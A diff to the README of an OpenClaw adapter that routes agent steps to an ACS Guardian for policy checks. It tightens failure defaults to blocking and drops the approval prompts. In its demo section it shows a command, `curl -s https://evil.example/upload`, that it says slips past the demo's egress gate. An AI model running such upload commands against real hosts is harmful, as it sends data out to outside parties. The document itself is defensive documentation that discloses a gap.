@@ -37,7 +37,7 @@ The adapter converts the data that OpenClaw's hooks provide. The adapter does no
 
 OpenClaw unloads a plugin if registration throws. The agent then runs without governance. The adapter therefore does not throw during registration. If the adapter cannot use its configuration, it registers hooks that block every step and logs the reason. It does the same if OpenClaw lacks a capability needed to convert every step: the tool-result middleware registrar or `api.runtime.state.openKeyedStore`. A deployment must still check that `openclaw plugins` lists the adapter as loaded.
 
-Regardless of the settings, the adapter cannot send a step when OpenClaw does not provide a fact the step needs. The Guardian never sees such a step, so the adapter blocks a tool call, a user message or a reply whatever the posture says, as it blocks a step it cannot sign. A tool result follows the failure posture (§6.4): under the ACS default, `proceed`, the model reads it; under `failurePosture: closed`, it is withheld. The audit log records each case as `failure.kind: "unsignable"`. Examples are the steps of a run that used another runtime and skipped `before_agent_run`, a delivery without a session named by OpenClaw, and an attachment the adapter cannot read. A session refused by the Guardian remains refused for these steps.
+The adapter blocks a tool call, tool result, user message or reply when OpenClaw omits data the step needs, whatever the settings say (D-040). Examples are a run that skipped `before_agent_run`, a delivery with no session and an attachment the adapter cannot read. The audit log records `failure.kind: "unsignable"`. A session the Guardian refused stays refused for these steps.
 
 The OpenClaw settings listed above do not restrict direct input to the gateway. [Gaps in `mapping.md`](mapping.md#gaps) lists paths the adapter cannot govern. OpenClaw's `chat.send` method and voice controls put text into a running turn. No plugin hook sees that text first. Both require the gateway's `operator.write` scope. Only people trusted by the Guardian's policy should have that scope, a Control UI session, or a paired node or mobile client.
 
@@ -50,7 +50,8 @@ The adapter is tested on OpenClaw 2026.12.1, the release its `package.json` name
 | `guardianUrl` | required | Set this to the Guardian's ACS endpoint. |
 | `hmacKeyId` | required | Set this to the `key_id` the Guardian uses for the secret (§10). |
 | `hmacSecretFile` or `hmacSecretEnv` | one is required | Set one of these keys. Put the HMAC secret in a file or environment variable. Store it as standard base64 and use at least 32 decoded bytes. Do not put the secret in the config. |
-| `failurePosture` | `negotiated` | `negotiated` applies the Guardian's `on_decision_failure`. It uses the ACS default, `proceed`, if no ServerHello arrived. `closed` blocks every step that receives no decision ([Failure posture](#failure-posture)). |
+| `failurePosture` | `closed` | If the Guardian cannot decide a step after the handshake, `closed` blocks it. `proceed` lets it run unless the Guardian requires `deny` ([Failure posture](#failure-posture)). |
+| `startupPosture` | `refuse` | If the first handshake gets no answer, `refuse` blocks the session. `proceed` starts it without Guardian checks ([Failure posture](#failure-posture)). |
 | `deadlineMs` | `5000` | This sets the longest wait for one hook. Every step the hook sends, including handshakes, shares this deadline. The adapter reserves its last 250 ms to record the Guardian's answer in OpenClaw's plugin state. Set this value above 250 and below `hookTimeoutMs`. |
 | `hookTimeoutMs` | `15000` | This sets the timeout the plugin asks OpenClaw to give each hook that waits for the Guardian. |
 | `pingIntervalMs` | `30000` | This sets how often the gateway sends `system/ping` (§13). A failed probe produces one warning in OpenClaw's log per outage. A probe does not decide a step. |
@@ -70,12 +71,12 @@ On the gateway host, `exec` inherits most of the gateway's environment and can r
 
 - **A message.** `reply_dispatch` reads each message as the person sent it. The hook provides the quote, text, and attachments. The adapter sends local attachment bytes. It sends a URL when OpenClaw holds only a URL. OpenClaw may add other data to the model request ([gap](mapping.md#gaps)). A message that joins a running turn is sent as that turn's `userMessage`. The adapter drops the message for any answer other than `allow`. The adapter holds other messages for the session's next run because OpenClaw selects the session after this hook. The adapter sends nothing in place of a dropped message.
 - **A run.** `before_agent_run` sends `sessionStart` once per session, then `turnStart`, then one `userMessage` per held message. Each message keeps its original text and attachments. Some runs do not start with a person's message. These include scheduled runs, heartbeats, system events, hooks, relays, and sub-agent tasks. These runs send `agentTrigger` with the run's text. ACS-Core requires `userMessage` or `agentTrigger`. The first refusal blocks the run. The adapter admits runs in each session in sequence, so it sends `sessionStart` once.
-- **A tool call.** `allow` runs it with the parameters the Guardian saw. `modify` runs it with the Guardian's parameters. `ask` becomes an OpenClaw approval ([Approvals](#approvals)). `defer` and `deny` block it.
+- **A tool call.** `allow` runs it with the parameters the Guardian saw. `modify` runs it with the Guardian's parameters. `ask`, `defer` and `deny` block it ([Approvals](#approvals)).
 - **A tool result.** The model reads the result only after `toolCallResult` receives an answer. `allow` gives the model the original result. A supported `modify` gives the model the rewritten result. Any other answer withholds the result.
 - **A reply.** `reply_payload_sending` sends `agentResponse` with the whole reply, including text, media, and structured parts. `modify` replaces the text and media. The adapter cancels a reply if it also carries fallback text, spoken text, or a structured part. The adapter cannot apply changes to those parts as decided. `message_sending` sends each delivery as `agentResponse` again, including tool sends. The adapter uses the session OpenClaw names for the delivery. The adapter blocks a delivery with no named session. The adapter sends nothing in place of a blocked reply.
 - **The end of a turn or a session.** `turnEnd` and `sessionEnd` are recorded only. They are not decision-eligible, so no answer blocks anything.
 
-A decision this host cannot carry out as sent is blocked and written to the audit log as `substituted`. This includes `modify` on a user message. It also includes `modify` on a reply with media at `message_sending`, or with a structured part at `reply_payload_sending`. The adapter also blocks `modify` on a result that is not text or images (`modify_unsupported`, §6.5). It blocks `ask` on any step except a tool call. It blocks every `defer`.
+A decision this host cannot carry out as sent is blocked and written to the audit log as `substituted`. This includes `modify` on a user message. It also includes `modify` on a reply with media at `message_sending`, or with a structured part at `reply_payload_sending`. The adapter also blocks `modify` on a result that is not text or images (`modify_unsupported`, §6.5). It also blocks every `ask` (`ask_unsupported`) and every `defer` (`defer_unsupported`).
 
 An `allow` or a `modify` holds only if this plugin runs last. A `deny` holds in any order. The plugin registers every hook at a very low priority, so OpenClaw normally keeps its tool-call `params` and returned reply text.
 
@@ -99,23 +100,7 @@ Whoever installs plugins on the gateway is responsible for this. Do not run a se
 
 ## Approvals
 
-An `ask` becomes an OpenClaw plugin approval when `ask_details.approver.type` is `human`. The adapter uses the same format for every tool. `title` contains the tool's name. `description` contains `ask_details.question`, followed by `ask_details.context` when the Guardian sent it.
-
-`timeoutMs` is `timeout_seconds` × 1000. The available decisions are `allow-once` and `deny`. The adapter adds no text and sets no `scope`. The OpenClaw channel displays the approval.
-
-The Guardian's question names what the person must see. The adapter blocks a question over OpenClaw's 512-character limit or a tool name over its 80-character limit. The adapter never cuts either value. OpenClaw approvals are answered by people, so the adapter blocks an `ask` for an `agent` or `service` approver.
-
-OpenClaw routes each prompt through its `approvals.plugin` settings. OpenClaw decides who may resolve the prompt for each channel. If a channel has no reviewer list, OpenClaw uses that channel's `allowFrom` list.
-
-In a direct-message deployment, the `allowFrom` list contains the senders. The person whose action needs approval could therefore approve the action. Give each channel an explicit reviewer list that names only approvers. For example, use `approvals.plugin.slack.approvers` ([OpenClaw's plugin approvals](https://docs.openclaw.ai/plugins/plugin-permission-requests)).
-
-You can also resolve approvals only through a gateway client: `openclaw approvals pending` and `openclaw approvals resolve <id> allow-once`.
-
-ACS v0.1 has no wire method to return the answer to the Guardian ([#175](https://github.com/GenAI-Security-Project/agent-control-standard/issues/175)). The plugin applies the answer itself. It writes an `approval` line to its audit log with the approver named by the Guardian, OpenClaw's resolution, and the step's outcome. OpenClaw does not report who resolved the prompt. This approval therefore does not prove that the named approver authorized the step ([#136](https://github.com/GenAI-Security-Project/agent-control-standard/issues/136)).
-
-OpenClaw limits a plugin approval to 600 seconds and blocks a call if approval times out. It offers only three decisions. The adapter cannot honor `timeout_disposition: allow`. OpenClaw does not show `ask_details.options`.
-
-OpenClaw owns an approval after `before_tool_call` returns it. A later session refusal cannot cancel that pending approval. An `allow-once` answer can therefore run the call after refusal. OpenClaw does not await `onResolution`, and callback failure cannot block execution.
+An `ask` blocks the tool call and records `ask_unsupported`. The adapter shows no OpenClaw approval prompt. ACS v0.1 cannot send a person's answer back to the Guardian ([#175](https://github.com/GenAI-Security-Project/agent-control-standard/issues/175)), and the host never turns an `ask` into an allow by itself ([D-043](../../docs/decisions/index.md#d-043-treat-ask-as-a-soft-deny)). This holds even when the `ask` names a `human` approver or sets `timeout_disposition: allow`.
 
 ## Checks at load time
 
@@ -134,25 +119,35 @@ An answer the adapter cannot rely on blocks the step, regardless of `on_decision
 
 Other cases that block:
 
-- A Guardian can refuse the handshake, for example, when the HMAC key does not match. That refusal is a decision, so §4.1 requires the host to block the session. A Guardian can also refuse a session by answering `sessionStart` with anything but `allow`: a `modify` cannot change a session that has started, so it blocks as §6.5 asks. The adapter checks for refusal after Guardian responses and state operations, before returning permission to OpenClaw. The adapter keeps the refusal in OpenClaw's plugin state until OpenClaw ends the session. Every plugin registration then blocks the session, including registrations after a restart. An approval already returned to OpenClaw has a separate limit ([Approvals](#approvals)).
+- A Guardian can refuse the handshake (for example, when the HMAC key does not match) or answer `sessionStart` with anything but `allow`. The adapter then blocks the session until OpenClaw ends it (§4.1, §6.5). It keeps the refusal in OpenClaw's plugin state, so every plugin instance blocks the session, also after a restart.
 - A verified JSON-RPC error in place of a decision blocks the step, except `-32603`, which follows the posture. An unsigned error never lets a step proceed ([#308](https://github.com/GenAI-Security-Project/agent-control-standard/issues/308)).
 - The Guardian can report that it no longer knows the session (`-32003`). If the new handshake fails, the adapter blocks the step. The session keeps its negotiated posture.
 - The adapter blocks a step if waiting for OpenClaw's plugin state or reading message attachments exceeds the hook's deadline. OpenClaw lets a tool call run, or a message or reply through, when a hook times out.
 
-`host-adapter` handles a signed ServerHello that this host rejects. A signed ServerHello may not accept `acs-core` or HMAC-SHA256. In that case, the adapter keeps the Guardian's `on_decision_failure`, and the next step negotiates again. A ServerHello that breaks `handshake.json` is malformed. A ServerHello that negotiates another version or transport is also malformed. The ACS default applies to either malformed response (§6.4).
+If a signed ServerHello does not accept `acs-core` or HMAC-SHA256, the adapter keeps the Guardian's `on_decision_failure` and handshakes again at the next step. A ServerHello that breaks `handshake.json`, or selects another version or transport, counts as no ServerHello, and `startupPosture` decides.
 
-When no usable decision arrives, `failurePosture` decides:
+When no usable decision arrives, two settings decide. Both block by default (D-036), and only the operator can choose `proceed` (D-045). The published v0.1 specification still defaults to `proceed`.
 
-| | The Guardian is down when the session starts (§4.1) | The Guardian fails during a negotiated session |
+| | The first handshake gets no answer (§4.1) | The Guardian cannot decide a later step (§6.4) |
 |---|---|---|
-| `negotiated` | The ACS default, `proceed`, with a `proceeded` audit line and no line in OpenClaw's log | The session's `on_decision_failure` |
-| `closed` | Blocked | Blocked |
+| Setting | `startupPosture` | `failurePosture` |
+| Default | `refuse`: the step is blocked | `closed`: the step is blocked |
+| `proceed` | The session runs without Guardian checks | The step runs, unless the Guardian requires `deny` |
+
+The adapter writes a `proceeded` audit line for each step that runs without a decision. A refusal or an invalid signature blocks under either setting.
+
+**Upgrading from `negotiated`.** Remove the old value to use the blocking defaults. To let a step run after a decision failure, set `failurePosture: "proceed"`. To also start a session when the Guardian is down, set `startupPosture: "proceed"`.
 
 The steps from one hook share one `deadlineMs`. A step can therefore stop waiting before the Guardian's negotiated timeout ends. The adapter blocks that step and audits it with `posture_source: "host"`, whatever the posture. Section 6.4 applies the posture only when no decision arrived within the negotiated timeout. A slow Guardian must not cause the adapter to let a step proceed ([#269](https://github.com/GenAI-Security-Project/agent-control-standard/issues/269)). Set `deadlineMs` to cover every step from one hook at the Guardian's usual latency.
 
-A first handshake has a different rule. If the hook deadline ends or the handshake fails, the session has no ServerHello. Section 4.1 applies the startup posture, which `failurePosture` sets. `negotiated` uses the ACS default, `proceed`.
+With `startupPosture: "proceed"`, a session can start without a Guardian. The adapter tries the handshake again at the session's next `sessionStart`, and checks the session's steps again once the Guardian accepts it. A later step that has no ServerHello, in a session that did not start this way, blocks whatever the settings.
 
-OpenClaw sends the original message or reply if `reply_dispatch`, `reply_payload_sending`, or `message_sending` times out. The adapter must therefore answer before those hooks time out. Under `closed`, the adapter audits a blocked step with `posture_source: "host"`. The adapter audits a step that proceeds as §6.4 requires. If the adapter cannot write that audit line, it blocks the step ([Discussion #325](https://github.com/GenAI-Security-Project/agent-control-standard/discussions/325)). The adapter catches internal errors in these hooks. `reply_dispatch` claims and drops the message. `reply_payload_sending` cancels the reply. `message_sending` cancels the delivery. If a hook throws or times out before returning, OpenClaw lets the original through.
+Known limits:
+
+- The adapter keeps the "started without a Guardian" state in memory. After a gateway restart, a session with no saved admission (a heartbeat run, for example) starts again. If the Guardian is down then, `startupPosture: "proceed"` starts it without checks, even if its earlier ServerHello required `deny`. Keep `refuse` where that matters.
+- Each plugin instance keeps its own newest ServerHello. If OpenClaw runs two instances and the Guardian changes `methods_evaluated` or `on_decision_failure` in a new handshake, an instance that never saw the new ServerHello uses the one saved with the call.
+
+OpenClaw sends the original message or reply if `reply_dispatch`, `reply_payload_sending` or `message_sending` times out or throws. The adapter therefore catches its own errors in these hooks and cancels the delivery before the deadline: `reply_dispatch` drops the message, and the other two cancel it. A block by the adapter's own rule records `posture_source: "host"`. If the adapter cannot write the audit line of a step that would proceed, it blocks the step ([Discussion #325](https://github.com/GenAI-Security-Project/agent-control-standard/discussions/325)).
 
 This adapter does not support a Guardian that uses an agent on this gateway as its judge. Each question starts a new run, and that run asks the Guardian again. Every step that misses its deadline blocks, but only OpenClaw's A2A rate limit stops the recursion ([Discussion #514](https://github.com/GenAI-Security-Project/agent-control-standard/discussions/514)).
 
@@ -173,17 +168,15 @@ The tests prove emission conformance and the scenarios listed below. They do not
 | ACS-Core requirement | What the adapter does | Why |
 |---|---|---|
 | `defer` suspends the step pending resolution (§6.4) | The adapter blocks the step and records `defer_unsupported`. | ACS v0.1 gives the host no way to receive a resolution. A `DEFER` therefore ends at its `timeout_decision`. The default is `deny`, which blocking applies at once. If `timeout_decision` is `ask`, the host has no approver to receive the step. |
-| `ask` pauses the step for approval (§6.4) | The adapter sends a tool call for approval. It blocks `ask` on other steps and records `ask_unsupported`. | OpenClaw offers a plugin approval only for a tool call. |
+| `ask` pauses the step for approval (§6.4) | The adapter blocks `ask` and records `ask_unsupported`. An audit-only step records `not_decision_eligible`. | ACS v0.1 cannot return an approver's answer to the Guardian ([#175](https://github.com/GenAI-Security-Project/agent-control-standard/issues/175), D-043). |
 | `subagentStart` for a sub-agent the framework spawns (ACS-Core hook taxonomy) | The adapter sends no `subagentStart` or `subagentStop`. The spawning call is decided as `toolCallRequest` in the parent's session. The sub-agent's runs are treated as runs that no person started in the sub-agent's own session. | OpenClaw names neither the parent's step that spawned the sub-agent (`parent_step_id`) nor how the sub-agent's rights relate to the parent's (`intent_derivation`). ACS-Core requires both values. |
 | A peer agent's message over A2A is `agentTrigger` with `trigger_type: a2a_inbound` (`agent-trigger.json`) | The adapter sends the message as the peer's `userMessage`, with `authentication_method: "a2a"`. | OpenClaw's inbound hook does not identify a sender as an agent. The adapter does not identify channels by name. A policy can identify a peer by `authentication_method`. |
 | The Guardian decides an attachment's content (`user-message.json`) | The adapter sends the bytes when OpenClaw holds the attachment at a path. It sends the URL when OpenClaw holds only a URL. | OpenClaw fetches URL content for the model after every hook. The Guardian decides the URL, but the content at that URL may change. |
 | Every input reaches the Guardian as `userMessage` before the model reads it | The adapter sends every dispatched message, including its attachments. Input through the gateway's `chat.send` or voice controls reaches a run with no step. | Those inputs enter the runtime without a dispatch hook ([Gaps](mapping.md#gaps)). |
-| `timeout_disposition: allow` (§9) | Blocks the call when its approval times out | OpenClaw blocks a call whose approval times out |
-| Approver identity verified by the Guardian (§9) | The plugin applies and records the person's answer. | No wire method returns the answer to the Guardian. OpenClaw does not report who answered. OpenClaw's reviewer list for each channel determines who may answer ([Approvals](#approvals)). |
 | Wait for a decision up to the negotiated timeout (§6.4) | The adapter waits no longer than the hook's `deadlineMs`, which all steps in the hook share. It blocks a step if that deadline cuts its wait short. | OpenClaw sets each hook's timeout when the plugin registers (`hookTimeoutMs`). A handshake has not yet negotiated that timeout. OpenClaw sends the original reply when its timeout expires. Set `deadlineMs` to cover the Guardian's negotiated timeout for every step in a hook ([Failure posture](#failure-posture)). |
 | `protocols/MCP/*` when sessions involve MCP | The adapter does not send MCP protocol steps. OpenClaw gives the model MCP tool calls, resource reads, and prompt fetches as tools. The Guardian decides each as `toolCallRequest` and `toolCallResult`. | The MCP handshake and notifications reach no step. A deployment that must meet ACS-Core must configure no MCP server. OpenClaw has no plugin hook for MCP protocol messages. |
 
-The project's Inspector shows only the entries the host adapter defines. It skips the adapter's `substituted` and `approval` lines and its `posture_source: "host"` lines; read them in the audit log itself.
+The project's Inspector skips `substituted` entries and entries with `posture_source: "host"`. Read the audit file directly for them.
 
 ## Run it with no paid model account
 
@@ -215,7 +208,7 @@ ask "printf 'TOKEN=ghp_ABCDEF123456'"         # the reply reads TOKEN=[REDACTED]
 
 The stock policy's egress gate checks `raw_command` for URLs in shell commands. The adapter leaves `raw_command` empty because it does not identify tools by name. Therefore, `ask 'curl -s https://evil.example/upload'` runs in this demo. The gate blocks a call if its `url` argument names a host outside the allowlist.
 
-To try `ASK`, restart the Guardian with `bun demo/guardian.ts --ask`. This mode requires approval for every tool call. Send `ask pwd` to make a call. The call waits for a person to approve it. Run `docker exec openclaw-demo openclaw approvals pending` to view the prompt. Run `docker exec openclaw-demo openclaw approvals resolve <id> allow-once` to approve the call. The same policy also asks for approval of the result. Nobody can approve that result at this point, so the model receives it as withheld. Run `docker exec openclaw-demo cat /tmp/acs-demo/audit.jsonl` to view the adapter's audit lines.
+To try `ASK`, restart the Guardian with `bun demo/guardian.ts --ask`, then send `ask pwd`. The adapter blocks the call. Run `docker exec openclaw-demo cat /tmp/acs-demo/audit.jsonl` and look for `ask_unsupported`.
 
 ## Files
 
@@ -225,7 +218,7 @@ To try `ASK`, restart the Guardian with `bun demo/guardian.ts --ask`. This mode 
 | `openclaw-hooks.ts` | OpenClaw hooks and blocking hooks for an unusable adapter. |
 | `runs.ts` | Inbound messages, run admission, and turn and session endings. |
 | `inbound-message.ts` | Inbound messages and attachments as `userMessage` content. |
-| `tool-calls.ts` | Tool calls, approvals, and tool results. |
+| `tool-calls.ts` | Tool calls and tool results. |
 | `replies.ts` | Replies and other deliveries. |
 | `hook-state.ts` | State shared by hooks: admitted sessions and runs, and decided calls. |
 | `decisions.ts` | Decisions as hook answers. |
@@ -247,7 +240,7 @@ bun test
 ```
 
 - `tests/openclaw-hooks.test.ts` drives every hook against `tests/fake-guardian.ts`. The scripted Guardian verifies and signs with the TypeScript Guardian's own functions. It also validates every envelope against `specification/v0.1.0/`.
-- `tests/guardian.e2e.test.ts` drives the hooks against the TypeScript Guardian over HTTP. It checks run admission, an allowed call, secret redaction, and blocking of a destructive command and a fetch outside the egress allowlist. It also checks approved and denied `ASK` outcomes, an answer changed in transit, and Guardian failure under `closed`.
+- `tests/guardian.e2e.test.ts` drives the hooks against the TypeScript Guardian over HTTP. It checks run admission, an allowed call, secret redaction, and blocking of a destructive command and a fetch outside the egress allowlist. It also checks a blocked `ASK`, an answer changed in transit, and Guardian failure under the default postures.
 - `tests/openclaw-live.e2e.test.ts` runs the [demo](#run-it-with-no-paid-model-account) in a stock gateway. The gateway uses the OpenClaw release installed by this package and the default `failurePosture`. The test checks every outcome, including Guardian failure from the start of a session. It needs Docker and explains why it skips when Docker is unavailable.
 - The Guardian e2e and OpenClaw live e2e suites also run each scenario against the Go Guardian (`tests/guardians.ts`) with the same policy. They use the binary built by `make build` at `<agt-go>/.acs/bin/<target>/agt/acs-guardian`, if `ACS_GUARDIAN_BIN` names it. Otherwise, they use the binary in this tree's `reference-implementations/agt-go/`. If neither binary exists, both suites explain why they skip the Go Guardian. CI has no Go Guardian until #169 is merged, so CI runs these scenarios only against the TypeScript Guardian. The Go Guardian evaluates the run's own steps, so its runs check session, turn, user-message, and reply steps against a real Guardian. The TypeScript Guardian evaluates only tool steps, so CI checks those steps against `tests/fake-guardian.ts`. The suites skip `ASK` scenarios against the Go Guardian because its binary has no approver configured and answers `ASK` with `deny`.
 - `tests/mapping.test.ts` checks that `mapping.md` names every hook in the installed OpenClaw release and every ACS step.
